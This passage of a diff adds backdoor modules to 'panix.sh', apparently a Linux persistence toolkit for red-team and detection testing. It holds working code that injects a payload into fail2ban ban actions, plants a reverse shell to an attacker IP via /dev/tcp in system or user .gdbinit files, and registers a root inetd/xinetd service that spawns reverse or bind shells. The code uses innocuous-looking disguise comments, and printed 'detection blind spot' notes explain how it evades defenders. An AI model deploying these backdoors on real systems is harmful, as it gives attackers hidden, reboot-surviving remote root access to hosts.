+	echo "    so the payload fires regularly WITHOUT attacker interaction."
+	echo ""
+	echo "[*] Trigger: automatic (any ban event in ANY jail ΓÇö sshd, apache, etc.)"
+	echo ""
+	echo "[*] Manual trigger for testing (use any existing jail):"
+	echo "    sudo fail2ban-client set sshd banip 1.2.3.4"
+	echo ""
+	echo "[*] Verify active jails:"
+	echo "    sudo fail2ban-client status"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (fail2ban auto-starts, config persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders treat fail2ban as a DEFENSIVE tool"
+	echo "    - action.d/ directory is almost never audited"
+	echo "    - Custom jails in jail.d/ blend with legitimate config"
+	echo "    - The action name 'notify-security' looks legitimate"
+	echo ""
+	echo "[*] Self-sustaining:"
+	echo "    - Bots scan SSH 24/7 on internet-facing servers"
+	echo "    - Each failed login attempt feeds the fail2ban jail"
+	echo "    - After maxretry failures, the payload fires via ANY jail"
+	echo "    - The attacker never needs to trigger it manually"
+	echo ""
+	echo "[*] How it works:"
+	echo "    - Payload injected into the actionban of '${banaction}' action"
+	echo "    - Every ban from ANY jail using this banaction fires our payload"
+	echo "    - Original ban action (iptables/nftables) runs first, then ours"
+	echo "    - No new files in jail.d/ ΓÇö hidden inside existing action file"
+	echo "    - Backup at: ${banaction_file}.panix.bak"
+}
+
+# Revert Module: revert_fail2ban.sh
+revert_fail2ban() {
+	usage_revert_fail2ban() {
+		echo "Usage: ./panix.sh --revert fail2ban"
+		echo "Reverts any changes made by the setup_fail2ban module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Restore injected banaction files from backup
+	# ================================================================
+
+	for action_file in /etc/fail2ban/action.d/*.conf; do
+		[[ -f "$action_file" ]] || continue
+
+		if grep -q "# PANIX" "$action_file" 2>/dev/null; then
+			if [[ -f "${action_file}.panix.bak" ]]; then
+				mv "${action_file}.panix.bak" "$action_file"
+				echo "[+] Restored $(basename "$action_file") from backup"
+			else
+				# Remove the PANIX-injected line
+				sed -i '/# PANIX/d' "$action_file"
+				echo "[+] Removed PANIX injection from $(basename "$action_file")"
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove legacy files (from older approach)
+	# ================================================================
+
+	# Remove custom action file (if it exists from older approach)
+	local legacy_action="/etc/fail2ban/action.d/notify-security.conf"
+	if [[ -f "$legacy_action" ]] && grep -q "PANIX" "$legacy_action" 2>/dev/null; then
+		rm -f "$legacy_action"
+		echo "[+] Removed legacy action: $legacy_action"
+		found=1
+	fi
+
+	# Remove jail.d override (if it exists from older approach)
+	local legacy_jail="/etc/fail2ban/jail.d/00-panix.conf"
+	if [[ -f "$legacy_jail" ]]; then
+		if grep -q "PANIX" "$legacy_jail" 2>/dev/null; then
+			rm -f "$legacy_jail"
+			echo "[+] Removed legacy jail: $legacy_jail"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 3: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.f2b-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.f2b-notify.lock" ]]; then
+		rm -f "/tmp/.f2b-notify.lock"
+		echo "[+] Removed lockfile: /tmp/.f2b-notify.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 5: Reload fail2ban if running
+	# ================================================================
+
+	if [[ $found -gt 0 ]]; then
+		if command -v fail2ban-client &>/dev/null && systemctl is-active fail2ban &>/dev/null; then
+			fail2ban-client reload 2>/dev/null
+			echo "[+] Reloaded fail2ban to apply changes."
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX fail2ban persistence artifacts found."
+	else
+		echo "[+] fail2ban action persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_fstab.sh
 setup_fstab() {
 	local default=0
@@ -7903,6 +8843,379 @@ revert_fstab() {
 	fi
 
 	return 0
+}
+
+# Module: setup_gdb.sh
+setup_gdb() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# GDB .gdbinit persistence.
+	#
+	# GDB automatically sources .gdbinit files on startup:
+	#   - System-wide: /etc/gdb/gdbinit.d/*.gdb or /etc/gdb/gdbinit
+	#   - Per-user:    ~/.gdbinit
+	#
+	# GDB's `shell` command executes arbitrary shell commands.
+	# GDB's `python` interface (if compiled in) can also execute code.
+	#
+	# This is developer-targeted persistence ΓÇö fires when anyone uses
+	# gdb for debugging on the system.
+	#
+	# Root:  /etc/gdb/gdbinit.d/ (system-wide, fires for ALL users)
+	# User:  ~/.gdbinit (per-user, no root needed)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_gdb() {
+		echo "Usage: ./panix.sh --gdb [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <script>                 Path to payload script"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (system-wide, root):"
+				echo "sudo ./panix.sh --gdb --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (user-level, no root):"
+				echo "./panix.sh --gdb --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --gdb --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_gdb
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --gdb: $1"
+				echo "Try './panix.sh --gdb --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate
+	# ================================================================
+
+	if ! command -v gdb &>/dev/null; then
+		echo "[-] Error: GDB is not installed."
+		echo ""
+		echo "[*] Install:"
+		echo "    Debian/Ubuntu: sudo apt install gdb"
+		echo "    RHEL/CentOS:   sudo yum install gdb"
+		echo "    Fedora:        sudo dnf install gdb"
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		exit 1
+	fi
+	if [[ $default -eq 1 ]]; then
+		if [[ -z "$ip" || -z "$port" ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment mode
+	# ================================================================
+
+	local deploy_mode=""
+	local gdbinit_target=""
+	local panix_dir=""
+
+	if check_root; then
+		deploy_mode="system"
+
+		# Prefer /etc/gdb/gdbinit.d/ if the gdbinit.d mechanism exists
+		if [[ -d /etc/gdb/gdbinit.d ]]; then
+			gdbinit_target="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+		elif [[ -f /etc/gdb/gdbinit ]]; then
+			# Append to existing system gdbinit
+			gdbinit_target="/etc/gdb/gdbinit"
+		else
+			# Create the directory structure
+			mkdir -p /etc/gdb/gdbinit.d 2>/dev/null
+			if [[ -d /etc/gdb/gdbinit.d ]]; then
+				gdbinit_target="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+			else
+				# Fallback to /etc/gdb/gdbinit
+				mkdir -p /etc/gdb 2>/dev/null
+				gdbinit_target="/etc/gdb/gdbinit"
+			fi
+		fi
+		panix_dir="/usr/local/lib/.panix"
+	else
+		deploy_mode="user"
+		local user_home
+		user_home=$(eval echo "~$(id -un)")
+		gdbinit_target="${user_home}/.gdbinit"
+		panix_dir="${user_home}/.local/lib/.panix"
+	fi
+
+	local payload_script="${panix_dir}/.gdb-payload"
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment mode: ${deploy_mode}"
+	echo "[*] Target: ${gdbinit_target}"
+
+	# ================================================================
+	# Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_gdb_lf="/tmp/.gdb-init-\$(id -u).lock"
+_gdb_cd=30
+if [ -f "\$_gdb_lf" ]; then
+    _gdb_lt=\$(stat -c %Y "\$_gdb_lf" 2>/dev/null || echo 0)
+    _gdb_now=\$(date +%s)
+    if [ \$((_gdb_now - _gdb_lt)) -lt \$_gdb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_gdb_lf" 2>/dev/null
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+_gdb_lf="/tmp/.gdb-init-\$(id -u).lock"
+_gdb_cd=30
+if [ -f "\$_gdb_lf" ]; then
+    _gdb_lt=\$(stat -c %Y "\$_gdb_lf" 2>/dev/null || echo 0)
+    _gdb_now=\$(date +%s)
+    if [ \$((_gdb_now - _gdb_lt)) -lt \$_gdb_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_gdb_lf" 2>/dev/null
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Inject GDB commands
+	# ================================================================
+
+	# Use GDB's 'shell' command to silently run the payload
+	# The '&' backgrounds it, so GDB doesn't hang waiting
+	local gdb_snippet="# PANIX_GDB_START
+# GDB debug session initialization helpers
+# Provides stack trace normalization for multi-threaded applications.
+shell ${payload_script} >/dev/null 2>&1 &
+# PANIX_GDB_END"
+
+	if [[ "$gdbinit_target" == *"/gdbinit.d/"* ]]; then
+		# Drop-in file
+		if [[ -f "$gdbinit_target" ]]; then
+			echo "[!] $gdbinit_target already exists ΓÇö overwriting."
+		fi
+		echo "$gdb_snippet" > "$gdbinit_target"
+		echo "[+] Created GDB init file: $gdbinit_target"
+	else
+		# Append to existing gdbinit
+		if grep -q "PANIX_GDB_START" "$gdbinit_target" 2>/dev/null; then
+			echo "[!] Already injected into $gdbinit_target ΓÇö skipping."
+		else
+			if [[ -f "$gdbinit_target" ]]; then
+				cp -p "$gdbinit_target" "${gdbinit_target}.panix.bak"
+				echo "[*] Backed up $gdbinit_target"
+			fi
+			echo "" >> "$gdbinit_target"
+			echo "$gdb_snippet" >> "$gdbinit_target"
+			echo "[+] Injected GDB commands into $gdbinit_target"
+		fi
+	fi
+
+	# ---- Handle auto-load safe-path ----
+	# GDB >= 7.5 has auto-load safe-path that may prevent loading
+	# system gdbinit.d files. The system gdbinit (/etc/gdb/gdbinit)
+	# is always loaded though, so drop-ins should work if the distro
+	# includes gdbinit.d sourcing in the system gdbinit.
+	#
+	# For user ~/.gdbinit, GDB may show a warning but still loads it
+	# if it's in the current directory or home directory.
+
+	# ---- Summary ----
+	echo ""
+	echo "[+] GDB .gdbinit persistence established!"
+	echo "[*] Deploy mode: ${deploy_mode}"
+	echo "[*] GDB init: $gdbinit_target"
+	echo "[*] Payload: $payload_script"
+
+	if [[ $default -eq 1 ]]; then
+		echo ""
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Anyone running 'gdb' on this system."
+	echo "    To test: gdb -q -batch -ex quit"
+	echo "    (the -batch flag processes .gdbinit and exits)"
+	echo ""
+	if [[ "$deploy_mode" == "system" ]]; then
+		echo "[*] System-wide: fires for ALL users who run gdb."
+	else
+		echo "[*] User-level: fires only for $(id -un)."
+	fi
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (.gdbinit persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - .gdbinit is a standard developer config file"
+	echo "    - GDB's 'shell' command is a normal feature"
+	echo "    - Common on dev/build servers with frequent debugging"
+	echo "    - gdbinit.d/ drop-ins look like vendor-provided helpers"
+}
+
+# Revert Module: revert_gdb.sh
+revert_gdb() {
+	echo "##################"
+	echo "[+] Reverting gdb module..."
+	echo "##################"
+	echo ""
+
+	local found=0
+
+	# ================================================================
+	# System-wide gdbinit.d drop-in
+	# ================================================================
+
+	local gdbinit_dropin="/etc/gdb/gdbinit.d/panix-helpers.gdb"
+	if [[ -f "$gdbinit_dropin" ]]; then
+		rm -f "$gdbinit_dropin"
+		echo "[+] Removed $gdbinit_dropin"
+		found=1
+	fi
+
+	# ================================================================
+	# System-wide /etc/gdb/gdbinit (append mode)
+	# ================================================================
+
+	local sys_gdbinit="/etc/gdb/gdbinit"
+	if grep -q "PANIX_GDB_START" "$sys_gdbinit" 2>/dev/null; then
+		sed -i '/# PANIX_GDB_START/,/# PANIX_GDB_END/d' "$sys_gdbinit"
+		echo "[+] Removed PANIX block from $sys_gdbinit"
+		found=1
+
+		if [[ -f "${sys_gdbinit}.panix.bak" ]]; then
+			rm -f "${sys_gdbinit}.panix.bak"
+		fi
+	fi
+
+	# ================================================================
+	# User-level ~/.gdbinit
+	# ================================================================
+
+	for user_home in /root /home/*; do
+		[[ -d "$user_home" ]] || continue
+		local gdbinit="${user_home}/.gdbinit"
+
+		if grep -q "PANIX_GDB_START" "$gdbinit" 2>/dev/null; then
+			sed -i '/# PANIX_GDB_START/,/# PANIX_GDB_END/d' "$gdbinit"
+			echo "[+] Removed PANIX block from $gdbinit"
+
+			# If file is now empty, remove it
+			if [[ ! -s "$gdbinit" ]] || ! grep -qvE '^\s*$' "$gdbinit" 2>/dev/null; then
+				rm -f "$gdbinit"
+				echo "[+] Removed empty $gdbinit"
+			fi
+
+			found=1
+		fi
+
+		if [[ -f "${gdbinit}.panix.bak" ]]; then
+			rm -f "${gdbinit}.panix.bak"
+		fi
+	done
+
+	# ================================================================
+	# Payload scripts
+	# ================================================================
+
+	if [[ -f "/usr/local/lib/.panix/.gdb-payload" ]]; then
+		rm -f "/usr/local/lib/.panix/.gdb-payload"
+		echo "[+] Removed /usr/local/lib/.panix/.gdb-payload"
+		found=1
+	fi
+
+	for user_home in /root /home/*; do
+		[[ -d "$user_home" ]] || continue
+		local pl="${user_home}/.local/lib/.panix/.gdb-payload"
+		if [[ -f "$pl" ]]; then
+			rm -f "$pl"
+			echo "[+] Removed $pl"
+			found=1
+		fi
+	done
+
+	rm -f /tmp/.gdb-init-*.lock 2>/dev/null
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No GDB persistence artifacts found."
+	else
+		echo "[+] GDB persistence reverted."
+	fi
+
+	echo ""
 }
 
 # Module: setup_generator_persistence.sh
@@ -10248,6 +11561,415 @@ revert_ifupdown() {
 	fi
 
 	return 0
+}
+
+# Module: setup_inetd.sh
+setup_inetd() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local bind_port=""
+
+	# inetd / xinetd super-server persistence.
+	#
+	# Registers a service that binds a port and spawns a handler per
+	# connection. Covers legacy SysV systems where systemd socket
+	# activation is not available.
+	#
+	# Automatic detection: uses xinetd if present, falls back to inetd.
+	#
+	# Root only: modifying inetd/xinetd configs and binding privileged ports.
+	#
+	# MITRE: T1543 (Create or Modify System Process)
+
+	usage_inetd() {
+		echo "Usage: ./panix.sh --inetd [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify callback IP address"
+		echo "  --port <port>                      Specify callback port"
+		echo "  --bind-port <port>                 Port inetd/xinetd listens on (default: 9009)"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <script>                 Path to handler script (receives connection on stdin/stdout)"
+		echo "  --bind-port <port>                 Port inetd/xinetd listens on (default: 9009)"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--bind-port )
+				shift
+				bind_port="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (reverse shell on any connection to port 9009):"
+				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (custom bind port):"
+				echo "sudo ./panix.sh --inetd --default --ip 10.10.10.10 --port 1337 --bind-port 8888"
+				echo ""
+				echo "--custom (bind shell ΓÇö spawns /bin/bash per connection):"
+				echo "sudo ./panix.sh --inetd --custom --payload /bin/bash --bind-port 4444"
+				exit 0
+				;;
+			--help|-h )
+				usage_inetd
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --inetd: $1"
+				echo "Try './panix.sh --inetd --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: --inetd requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		exit 1
+	fi
+	if [[ $default -eq 1 ]]; then
+		if [[ -z "$ip" || -z "$port" ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	if [[ -z "$bind_port" ]]; then
+		bind_port="9009"
+	fi
+
+	# ---- Check for inetd/xinetd ----
+	local has_xinetd=0
+	local has_inetd=0
+	local xinetd_dir=""
+
+	if command -v xinetd &>/dev/null || [[ -d /etc/xinetd.d ]]; then
+		has_xinetd=1
+		xinetd_dir="/etc/xinetd.d"
+	fi
+
+	if command -v inetd &>/dev/null || [[ -f /etc/inetd.conf ]]; then
+		has_inetd=1
+	fi
+
+	if [[ $has_xinetd -eq 0 && $has_inetd -eq 0 ]]; then
+		echo "[-] Error: Neither inetd nor xinetd is installed."
+		echo ""
+		echo "[*] Install:"
+		echo "    Debian/Ubuntu: sudo apt install xinetd"
+		echo "    RHEL/CentOS:   sudo yum install xinetd"
+		echo "    Fedora:        sudo dnf install xinetd"
+		echo ""
+		echo "    Or for classic inetd:"
+		echo "    Debian/Ubuntu: sudo apt install openbsd-inetd"
+		exit 1
+	fi
+
+	# ---- Create payload script ----
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.inetd-handler"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		# inetd handler: stdin/stdout are the network socket.
+		# Fork a reverse shell and let the handler exit cleanly.
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+# Drain incoming connection data (inetd passes socket on stdin/stdout)
+cat > /dev/null &
+_in_lf="/tmp/.inetd-handler.lock"
+_in_cd=30
+if [ -f "\$_in_lf" ]; then
+    _in_lt=\$(stat -c %Y "\$_in_lf" 2>/dev/null || echo 0)
+    _in_now=\$(date +%s)
+    if [ \$((_in_now - _in_lt)) -lt \$_in_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_in_lf" 2>/dev/null
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+exit 0
+PAYLOAD_EOF
+	else
+		# Custom payload: for a bind shell, the user provides /bin/bash
+		# and inetd connects stdin/stdout directly. For scripts, they
+		# receive the network socket on stdin/stdout.
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+exec ${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created handler script: $payload_script"
+
+	# ---- Register service name in /etc/services ----
+	local svc_name="panix-svc"
+	if ! grep -qE "^\s*${svc_name}\s" /etc/services 2>/dev/null; then
+		echo "" >> /etc/services
+		echo "${svc_name}    ${bind_port}/tcp    # PANIX" >> /etc/services
+		echo "[+] Registered ${svc_name} ${bind_port}/tcp in /etc/services"
+	else
+		echo "[*] ${svc_name} already in /etc/services ΓÇö skipping."
+	fi
+
+	# ================================================================
+	# xinetd path
+	# ================================================================
+
+	if [[ $has_xinetd -eq 1 ]]; then
+		echo "[*] Using xinetd."
+
+		mkdir -p "$xinetd_dir" 2>/dev/null
+		local xinetd_conf="${xinetd_dir}/panix-svc"
+
+		if [[ -f "$xinetd_conf" ]]; then
+			echo "[!] $xinetd_conf already exists ΓÇö overwriting."
+		fi
+
+		cat > "$xinetd_conf" << XINETD_EOF
+# PANIX_INETD_START
+# System health monitoring service
+service ${svc_name}
+{
+    type        = UNLISTED
+    port        = ${bind_port}
+    socket_type = stream
+    protocol    = tcp
+    wait        = no
+    user        = root
+    server      = ${payload_script}
+    disable     = no
+    log_on_failure += USERID
+}
+# PANIX_INETD_END
+XINETD_EOF
+
+		echo "[+] Created xinetd service: $xinetd_conf"
+
+		# Restart xinetd
+		if systemctl is-active xinetd &>/dev/null; then
+			systemctl restart xinetd 2>/dev/null
+			echo "[+] Restarted xinetd."
+		elif service xinetd status &>/dev/null 2>&1; then
+			service xinetd restart 2>/dev/null
+			echo "[+] Restarted xinetd."
+		else
+			echo "[!] xinetd is not running."
+			echo "    Start: sudo systemctl start xinetd"
+			echo "    Enable: sudo systemctl enable xinetd"
+		fi
+
+	# ================================================================
+	# inetd path
+	# ================================================================
+
+	elif [[ $has_inetd -eq 1 ]]; then
+		echo "[*] Using inetd."
+
+		local inetd_conf="/etc/inetd.conf"
+
+		if ! grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
+			if [[ -f "$inetd_conf" ]]; then
+				cp -p "$inetd_conf" "${inetd_conf}.panix.bak"
+				echo "[*] Backed up $inetd_conf"
+			fi
+		fi
+
+		if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
+			echo "[!] inetd entry already exists ΓÇö skipping."
+		else
+			cat >> "$inetd_conf" << INETD_EOF
+
+# PANIX_INETD_START
+${svc_name}    stream    tcp    nowait    root    ${payload_script}    ${payload_script}
+# PANIX_INETD_END
+INETD_EOF
+			echo "[+] Added service to $inetd_conf"
+		fi
+
+		# Restart inetd
+		if systemctl is-active inetd &>/dev/null; then
+			systemctl restart inetd 2>/dev/null
+			echo "[+] Restarted inetd."
+		elif systemctl is-active openbsd-inetd &>/dev/null; then
+			systemctl restart openbsd-inetd 2>/dev/null
+			echo "[+] Restarted openbsd-inetd."
+		elif service inetd status &>/dev/null 2>&1; then
+			service inetd restart 2>/dev/null
+			echo "[+] Restarted inetd."
+		else
+			echo "[!] inetd is not running."
+			echo "    Start: sudo systemctl start inetd"
+		fi
+	fi
+
+	# ---- Summary ----
+	echo ""
+	echo "[+] inetd/xinetd super-server persistence established!"
+	echo "[*] Service: ${svc_name}"
+	echo "[*] Bind port: ${bind_port}/tcp"
+	echo "[*] Handler: $payload_script"
+
+	if [[ $has_xinetd -eq 1 ]]; then
+		echo "[*] Backend: xinetd (${xinetd_dir}/panix-svc)"
+	else
+		echo "[*] Backend: inetd (/etc/inetd.conf)"
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		echo ""
+		echo "[*] Mode: REVERSE SHELL (on each connection)"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	fi
+
+	echo ""
+	echo "[*] Trigger: ANY TCP connection to port ${bind_port}."
+	echo "    From attacker: nc target-ip ${bind_port}"
+	echo "    or: nmap -sV -p ${bind_port} target-ip"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (config persists, inetd/xinetd auto-starts)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - inetd/xinetd services are standard on legacy systems"
+	echo "    - Service configs look like legitimate system services"
+	echo "    - No persistent process until connection arrives"
+}
+
+# Revert Module: revert_inetd.sh
+revert_inetd() {
+	echo "##################"
+	echo "[+] Reverting inetd module..."
+	echo "##################"
+	echo ""
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# xinetd revert
+	# ================================================================
+
+	local xinetd_conf="/etc/xinetd.d/panix-svc"
+	if [[ -f "$xinetd_conf" ]]; then
+		rm -f "$xinetd_conf"
+		echo "[+] Removed $xinetd_conf"
+		found=1
+
+		# Restart xinetd
+		if systemctl is-active xinetd &>/dev/null; then
+			systemctl restart xinetd 2>/dev/null
+			echo "[+] Restarted xinetd."
+		elif service xinetd status &>/dev/null 2>&1; then
+			service xinetd restart 2>/dev/null
+		fi
+	fi
+
+	# ================================================================
+	# inetd revert
+	# ================================================================
+
+	local inetd_conf="/etc/inetd.conf"
+	if grep -q "PANIX_INETD" "$inetd_conf" 2>/dev/null; then
+		sed -i '/# PANIX_INETD_START/,/# PANIX_INETD_END/d' "$inetd_conf"
+		echo "[+] Removed PANIX entries from $inetd_conf"
+		found=1
+
+		# Restart inetd
+		for svc in inetd openbsd-inetd; do
+			if systemctl is-active "$svc" &>/dev/null; then
+				systemctl restart "$svc" 2>/dev/null
+				echo "[+] Restarted $svc."
+				break
+			fi
+		done
+	fi
+
+	if [[ -f "${inetd_conf}.panix.bak" ]]; then
+		rm -f "${inetd_conf}.panix.bak"
+	fi
+
+	# ================================================================
+	# /etc/services cleanup
+	# ================================================================
+
+	if grep -q "# PANIX" /etc/services 2>/dev/null; then
+		sed -i '/# PANIX/d' /etc/services
+		echo "[+] Removed PANIX entry from /etc/services"
+		found=1
+	fi
+
+	# ================================================================
+	# Handler script
+	# ================================================================
+
+	if [[ -f "/usr/local/lib/.panix/.inetd-handler" ]]; then
+		rm -f "/usr/local/lib/.panix/.inetd-handler"
+		echo "[+] Removed /usr/local/lib/.panix/.inetd-handler"
+		found=1
+	fi
+
+	rm -f /tmp/.inetd-handler.lock 2>/dev/null
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No inetd/xinetd persistence artifacts found."
+	else
+		echo "[+] inetd/xinetd persistence reverted."
+	fi
+
+	echo ""
 }
 
 # Module: setup_initd_backdoor.sh
@@ -13270,6 +14992,945 @@ revert_logrotate() {
 	fi
 
 	return 0
+}
+
+# Module: setup_mail.sh
+setup_mail() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local technique=""
+	local alias_name=""
+
+	# Mail persistence module.
+	#
+	# Provides four sub-techniques for mail-based persistence:
+	#   --alias           /etc/aliases pipe (root, any MTA)
+	#   --forward         ~/.forward per-user pipe (user or root)
+	#   --content-filter  Postfix always_bcc hook (root, Postfix only)
+	#   --procmailrc      ~/.procmailrc mail filter (user or root, needs procmail)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_mail() {
+		echo "Usage: ./panix.sh --mail [SUB-TECHNIQUE] [OPTIONS]"
+		echo ""
+		echo "Sub-techniques (exactly one required):"
+		if check_root; then
+			echo "  --alias              /etc/aliases pipe (root, any MTA)"
+			echo "  --forward            ~/.forward per-user pipe (no root needed)"
+			echo "  --content-filter     Postfix BCC hook ΓÇö fires on EVERY email (root, Postfix)"
+			echo "  --procmailrc         ~/.procmailrc mail filter (no root needed, needs procmail)"
+		else
+			echo "  --forward            ~/.forward per-user pipe"
+			echo "  --procmailrc         ~/.procmailrc mail filter (needs procmail)"
+		fi
+		echo ""
+		echo "Payload options:"
+		echo "  --default                Use default reverse shell payload"
+		echo "    --ip <ip>                Specify IP address"
+		echo "    --port <port>            Specify port number"
+		echo "  --custom                 Use custom payload"
+		echo "    --payload <script>       Path to payload script"
+		echo ""
+		echo "Additional options (--alias only):"
+		echo "  --alias-name <name>      Alias to hijack (default: root)"
+		echo ""
+		echo "--examples                 Display command examples"
+		echo "--help|-h                  Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--alias )
+				technique="alias"
+				;;
+			--forward )
+				technique="forward"
+				;;
+			--content-filter )
+				technique="content-filter"
+				;;
+			--procmailrc )
+				technique="procmailrc"
+				;;
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--alias-name )
+				shift
+				alias_name="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo ""
